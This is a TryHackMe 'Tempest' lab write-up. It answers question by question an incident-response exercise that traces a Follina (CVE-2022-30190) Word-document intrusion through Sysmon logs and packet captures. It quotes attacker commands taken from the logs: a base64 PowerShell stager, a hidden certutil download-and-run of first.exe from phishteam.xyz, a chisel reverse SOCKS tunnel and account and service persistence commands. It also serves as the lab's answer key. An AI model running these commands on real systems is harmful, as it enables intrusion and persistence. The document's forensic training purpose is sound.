@@ -1,0 +1,287 @@
+Write up for Try Hack Me room (Tempest)
+
+    Task 1. Introduction
+        Start up the Lab machine and wait for it to fully initialize.
+    
+    Task 2. Preparation - Log Analysis
+        Read the description of Log Analysis and Event Correlation.
+    
+    Task 3. Preparation - Tools and Artifacts
+        Familiarize yourself with the tools provided in this section.
+        Learn how to get a file hash, parse logs into readable formats, and analyze logs given the provided tools and artifacts.
+
+        q1. What is the SHA256 hash of the capture.pcapng file?
+            Method - Use powershell Get-FileHash to obtain the SHA256 hash of the file.
+            * Command: Get-FileHash .\capture.pcapng -Algorithm SHA256
+        a1. CB3A1E6ACFB246F256FBFEFDB6F494941AA30A5A7C3F5258C3E63CFA27A23DC6
+
+        q2. What is the SHA256 hash of the sysmon.evtx file?
+            Method - Use powershell Get-FileHash to obtain the SHA256 hash of the file.
+            * Command: Get-FileHash .\sysmon.evtx -Algorithm SHA256
+        a2. 665DC3519C2C235188201B5A8594FEA205C3BCBC75193363B87D2837ACA3C91F
+
+        q3. What is the SHA256 hash of the windows.evtx file?
+            Method - Use powershell Get-FileHash to obtain the SHA256 hash of the file.
+            * Command: Get-FileHash .\windows.evtx -Algorithm SHA256
+        a3. D0279D5292BC5B25595115032820C978838678F4333B725998CFE9253E186D60
+
+    Task 4. Initial Access - Malicious Document
+        In this task, we will analyze a malicious document that was downloaded.
+        Find out who and wich workstation it originated from.
+        What domain the attacker used to deliver the malicious document.
+        Map the attack to a CVE (Common Vulnerabilities and Exposures).
+
+        q4. The user of this machine was compromised by a malicious document. What is the file name of the document?
+            Method - Analyze the logs in Sysmon View to identify the malicious document.
+            Context - The incident tells us the malicious document has a .doc extension, and the document was downloaded via chrome.exe.
+            * Import the sysmon.xml logs into Sysmon View.
+            * Look for chrome.exe activity that involves downloading a .doc file.
+            * The logs events show that chrome was opened, a dns query was made and a .doc file was downloaded.
+            * Identify the specific .doc file.
+        a4. free_magicules.doc
+
+        q5. What is the name of the compromised user and machine?
+            Method - Using the identified .doc file, seach the sysmon.csv logs in TimeLine Explorer to find the user and machine associated with the download.
+            * Open the sysmon.csv logs in TimeLine Explorer.
+            * Searching for free_magicules.doc in the logs, we can see the events related to its download.
+            * We can see the User Name field User Name = TEMPEST\benimaru in all the related searched events.
+        note - Format: username-machine name 
+        a5. benimaru-TEMPEST
+
+        q6. What is the PID of the Microsoft Word process that opened the malicious document?
+            Method - Using the identified .doc file, search the sysmon.csv logs in TimeLine Explorer to find the PID.
+            * Using the relevant search events pull up from the last question, we can see there is an event with the field value of 1.
+            * The field value of 1 corresponds to a Process Creation event.
+            * In this event, look for the Process ID (PID) value related to the event.
+        a6. 496
+
+        q7. Based on Sysmon logs, what is the IPv4 address resolved by the malicious domain used in the previous question?
+            Method - Use Sysmon View to identify the dns query that was made then correlate its IP address in TimeLine Explorer.
+            * Open Sysmon View and look for suspicious DNS queries remember that the attacker used chrome.exe.
+            * Identify the domain used in the DNS query, then search for this domain in TimeLine Explorer.
+            * Filtering by the PID we got previously and searching for the domain we identify events containing a QueryResult field containing an IP addrss.
+        a7. 167.71.199.191
+
+        q8. What is the base64 encoded string in the malicious payload executed by the document?
+            Method - Use TimeLine Explorer to filter for the Parent Process ID 496 we identified previously.
+            * Apply filter in Payload Data5 column to identify relevant events.
+            * Look for the field containing the base64 encoded string in the filtered events.
+        a8. JGFwcD1bRW52aXJvbm1lbnRdOjpHZXRGb2xkZXJQYXRoKCdBcHBsaWNhdGlvbkRhdGEnKTtjZCAiJGFwcFxNaWNyb3NvZnRcV2luZG93c1xTdGFydCBNZW51XFByb2dyYW1zXFN0YXJ0dXAiOyBpd3IgaHR0cDovL3BoaXNodGVhbS54eXovMDJkY2YwNy91cGRhdGUuemlwIC1vdXRmaWxlIHVwZGF0ZS56aXA7IEV4cGFuZC1BcmNoaXZlIC5cdXBkYXRlLnppcCAtRGVzdGluYXRpb25QYXRoIC47IHJtIHVwZGF0ZS56aXA7Cg==
+
+        q9. What is the CVE number of the exploit used by the attacker to achieve a remote code execution?
+            Method - Use the information gathered from the previous questions to identify the exploit used.
+            * Using external search, look up keywords related to the exploit, and how the process was used by the attacker note how a malicious document can lead to a Based64 encoded Powershell command execution.
+        a9. 2022-30190
+
+    Task 5. Initial Access - Stage 2 Execution
+        Follow the execution chain from the malicious document.
+
+        q10. The malicious execution of the payload wrote a file on the system. What is the full target path of the payload?
+            Method - Decode the Base64 encoded string obtained in the previous question to reveal the commands executed by the payload.
+            * Use a Base64 decoder to decode the string, we are using cyberchef.
+            * Piece together the command from the decoded content.
+            * The first part of the command is '$app=[Environment]::GetFolderPath('ApplicationData')', running this command in powershell gives use the path 'C:\Users\user\AppData\Roaming'
+            * Now we know from the previous steps that the user was benimaru so lets replace 'user' with 'benimaru' in the path, giving us 'C:\Users\benimaru\AppData\Roaming'
+            * Continuing we have 'cd "$app\Microsoft\Windows\Start Menu\Programs\Startup"' the command changes directory lets replace '$app' with 'C:\Users\benimaru\AppData\Roaming', giving us 'C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup'
+            * Finally put it all together and we have the full target path of the directory where the payload will write the file.
+        a10. C:\Users\benimaru\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+
+        q11. The implanted payload executes once the user logs into the machine. What is the executed command upon a successful login of the compromised user?
+            Method - Look for commands that are executed upon user login.
+            * Key insight: Anything in the Startup folder is launched by explorer.exe as its parent process when the user logs in.
+            * Using TimeLine Explorer filter for Event ID 1 (Process Creation) and parrent process of explorer.exe.
+            * Locating the event we can see a powershell command was executed.
+        a11. C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -w hidden -noni certutil -urlcache -split -f 'http://phishteam.xyz/02dcf07/first.exe' C:\Users\Public\Downloads\first.exe; C:\Users\Public\Downloads\first.exe
+
+        q12. Based on Sysmon logs, what is the SHA256 hash of the malicious binary downloaded for stage 2 execution?
+            Method - Filter the sysmon logs in TimeLine Explorer for Event ID 1 (Process Creation) and search for the binary 'first.exe' being executed.
+            * In the Executable Info Column make sure the first.exe process is being executed.
+            * Note the SHA256 hash in the Payload Data3 column.
+        a12. CE278CA242AA2023A4FE04067B0A32FBD3CA1599746C160949868FFC7FC3D7D8
+
+        q13. The stage 2 payload downloaded establishes a connection to a c2 server. What is the domain and port used by the attacker?
+            Method - Look for DNS queries or network connections made by the malicious binary 'first.exe'.
+            * Filter the sysmon logs for Event ID 22 (DNS Query) and look for queries made by the 'first.exe' process.
+            * Note the Query Name and IP address, then open wireshark and search for the corresponding IP address to identify the port used.
+        a13. resolvecyber.xyz:80
+    Task 6. Initial Access - Malicious Document Traffic
+
+        q14. What is the URL of the malicious payload embedded in the document? Format: full URL, including http://
+            Method - Analyze the network traffic generated by the c2 server.
+            * Open brim and load the network traffic capture.
+            * Filter for http requests and filter for the domain identified in the previous task (resolvecyber.xyz).
+            * Note the uri that is being requested by the http request to the domain resolvecyber.xyz.
+        a14. http://phishteam.xyz/02dcf07/index.html
+
+        q15. What is the encoding used by the attacker on the c2 connection?
+            Method - Filter the network traffic for connections to the c2 server.
+            * Open brim and load the network traffic capture.
+            * Filter for connections to the domain resolvecyber.xyz.
+            * Inspect the uri and use a tool like CyberChef to decode the data and determine the encoding used by the attacker.
+        a15. Base64
+
+        q16.The malicious c2 binary sends a payload using a parameter that contains the executed command results. What is the parameter used by the binary?
+            Method - Analyze the network traffic for the c2 connection.
+            * Note the uri parameter we identified in the previous question.
+            * Look for the parameter which follows a (?) symbol in the uri.
+        a16. q
+
+        q17. The malicious c2 binary connects to a specific URL to get the command to be executed. What is the URL used by the binary?
+            Method - Again, analyze the network traffic for the c2 connection.
+            * Note the uri parameter we identified in the previous questions.
+            * Look for the path in the uri the procceds the parameter identified in the previous question.
+        a17. /9ab62b5
+
+        q18.What is the HTTP method used by the binary?
+            Method - Analyze the network traffic for the c2 connection.
+            * Using Brim and filtering for the domain we have been using for the previous few questions.
+            * Look for the method column in the packet details.
+        a18. GET
+
+        q19. Based on the user agent, what programming language was used by the attacker to compile the binary?
+            Method - Analyze the network traffic for the c2 connection.
+            * Using Brim and filtering for the domain we have been using for the previous few questions.
+            * Look for the user agent column in the packet details.
+        a19. nim
+
+    Task 7. Discovery - Internal Reconnaissance
+
+        q20. The attacker was able to discover a sensitive file inside the machine of the user. What is the password discovered on the aforementioned file?
+            Method - Analyze the network traffic used by the c2 connection.
+            * Using Brim filter for the domain the c2 server is communicating with.
+            * Identify the encoded data in the uri, the decode the reqests using a tool like CyberChef.
+            * We discovered the password sent in plain text within the decoded data.
+        a20. infernotempest
+
+        q21. The attacker then enumerated the list of listening ports inside the machine. What is the listening port that could provide a remote shell inside the machine?
+            Method - Analyze the network traffic used by the c2 connection.
+            * Using Brim filter for the domain the c2 server is communicating with.
+            * Look for the decoded data in the uri that contains information about the listening ports.
+            * Identify the port that could provide a remote shell inside the machine.
+        a21. 5985
+
+        q22. The attacker then established a reverse socks proxy to access the internal services hosted inside the machine. What is the command executed by the attacker to establish the connection?
+            Method - Identify the command using the encoded data in the network traffic.
+            * One of the decoded requests downloaded a ch.exe file from the malicious server.
+            * Seach TimeLine Explorer sysmon logs for the malicious binary.
+            * Identify the command under the Exacuteble Info column.
+        a22. C:\Users\benimaru\Downloads\ch.exe client 167.71.199.191:8080 R:socks
+
+        q23. What is the SHA256 hash of the binary used by the attacker to establish the reverse socks proxy connection?
+            Method - Find the SHA256 hash of the binary in Timeline Explorer sysmon logs.
+            * Search for the malicious binary ch.exe.
+            * Identify the SHA256 hash under the File Payload Data3 column.
+        a23. 8A99353662CCAE117D2BB22EFD8C43D7169060450BE413AF763E8AD7522D2451
+
+        q24. What is the name of the tool used by the attacker based on the SHA256 hash? Provide the answer in lowercase.
+            Method - Use an online search method to find the tool associated with the SHA256 hash.
+            * Copy the SHA256 hash of the binary.
+            * Paste the hash into an online search engine or a malware database.
+            * Identify the name of the tool used by the attacker.
+        a24. chisel
+
+        q25. The attacker then used the harvested credentials from the machine. Based on the succeeding process after the execution of the socks proxy, what service did the attacker use to authenticate?
+            Method - Using the hash of the tool research what service it can interact with for authentication.
+            * Search for the tool chisel and its capabilities.
+            * Identify the service that the attacker used to authenticate after establishing the socks proxy.
+            * cross-reference the port used by the attacker we identified earlier.
+        a25. winrm
+
+    Task 8. Privilege Escalation - Exploiting Privileges
+        
+        q26. After discovering the privileges of the current user, the attacker then downloaded another binary to be used for privilege escalation. What is the name and the SHA256 hash of the binary?
+            Method - Identify the binary used for privilege escalation in Timeline Explorer sysmon logs.
+            * Search for newly downloaded binaries after the privilege discovery.
+            * Identify the name and SHA256 hash under the File Payload Data3 column.
+        a26. spf.exe,8524FBC0D73E711E69D60C64F1F1B7BEF35C986705880643DD4D5E17779E586D
+
+        q27. Based on the SHA256 hash of the binary, what is the name of the tool used?
+            Method - Use an online search method to find the tool associated with the SHA256 hash.
+            * Copy the SHA256 hash of the binary.
+            * Paste the hash into an online search engine or a malware database.
+            * Identify the name of the tool used by the attacker.
+        a27. printspoofer
+    
+        q28. The tool exploits a specific privilege owned by the user. What is the name of the privilege?
+            Method - Research the capabilities of the tool to determine which privilege it exploits.
+            * Search for the tool printspoofer and its functionality.
+            * Identify the privilege that the tool exploits for privilege escalation.
+        a28. SeImpersonatePrivilege
+
+        q29. Then, the attacker executed the tool with another binary to establish a c2 connection. What is the name of the binary?
+            Method - Search the sysmon logs for the spf binary execution.
+            * Look for the command line or process creation events related to spf.exe.
+            * Identify the other binary used alongside spf.exe to establish the c2 connection.
+        a29. final.exe
+
+        q30. The binary connects to a different port from the first c2 connection. What is the port used?
+            Method - Search the sysmon logs for final.exe execution.
+            * Look for the IP address final.exe is connecting to.
+            * Using the IP address, (167.71.222.162) search for the port in network analyser like wireshark or brim.
+        a30. 8080
+    Task 9. Actions on Objectives - Fully-owned Machine
+        
+        q31. Upon achieving SYSTEM access, the attacker then created two users. What are the account names?
+            Method - Search the sysmon logs for user creation events.
+            * Look for process creation events related to useradd or net user commands.
+            * Identify the account names of the newly created users.
+        a31. shion,shuna
+
+        q32. Prior to the successful creation of the accounts, the attacker executed commands that failed in the creation attempt. What is the missing option that made the attempt fail?
+            Method - Search the sysmon logs for failed user creation attempts.
+            * Look for process creation events related to useradd or net user commands that failed.
+            * Identify the missing option that caused the failure.
+        a32. /add
+
+        q33. Based on windows event logs, the accounts were successfully created. What is the event ID that indicates the account creation activity?
+            Method - External reasch user creation event IDs in Windows.
+            * Search for Windows event IDs related to user account creation.
+            * Identify the event ID that indicates successful account creation.
+        a33. 4720
+
+        q34. The attacker added one of the accounts in the local administrator's group. What is the command used by the attacker?
+            Method - Search the sysmon logs for group modification events.
+            * Look for process creation events related to net localgroup or net group commands.
+            * Identify the command used to add the account to the local administrator's group.
+        a34. net localgroup administrators shion /add
+
+        q35. Based on windows event logs, the account was successfully added to a sensitive group. What is the event ID that indicates the addition to a sensitive local group?
+            Method - External research Windows event IDs for group modifications.
+            * Search for Windows event IDs related to adding users to local groups.
+            * Identify the event ID that indicates successful addition to a sensitive local group.
+        a35. 4732
+
+        q36. After the account creation, the attacker executed a technique to establish persistent administrative access. What is the command executed by the attacker to achieve this?
+            Method - Search the sysmon logs for persistent access techniques.
+            * Look for process creation events related to registry modifications or scheduled tasks.
+            * Identify the command executed by the attacker to establish persistent administrative access.
+        a36. C:\Windows\system32\sc.exe \\TEMPEST create TempestUpdate binpath= C:\ProgramData\final.exe start= auto
+
+After thoughts and conclusions:
+
+- The malicious Word document exploited CVE-2022-30190 to execute a Base64-encoded PowerShell payload.
+- A startup payload established C2 communication and enabled internal discovery, credential harvesting, and reverse proxy access.
+- Chisel and WinRM facilitated lateral access, while PrintSpofer exploited SeImpersonatePrivilege to achieve SYSTEM access.
+- The attacker created accounts, added one to Administrators, and installed final.exe as an automatic service for persistence.
+- Defenses should include prompt patching, script and macro restrictions, privilege monitoring, startup/service auditing, and alerting on account changes.
+
+
+        
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
